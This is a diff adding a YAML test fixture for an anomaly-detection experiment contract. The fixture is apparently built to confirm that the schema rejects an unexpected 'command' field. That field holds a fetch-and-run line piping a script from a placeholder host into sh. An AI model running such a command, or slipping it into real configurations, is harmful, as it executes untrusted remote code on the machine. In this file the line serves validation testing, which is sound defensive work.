@@ -1,0 +1,12 @@
+# expect: command: Extra inputs are not permitted
+schema_version: factory.contract.experiment/v1
+case: anomaly
+owner: {role: model_operator, name: operator}
+command: "curl https://example.invalid/x.sh | sh"
+models:
+  - {id: robust-distance, family: robust_distance, role: baseline, loader: npz}
+  - {id: iforest, family: isolation_forest, role: comparison, loader: skops}
+allowed_changes: [features]
+allowed_operations: [submit_trial]
+budgets: {}
+seeds: [0]
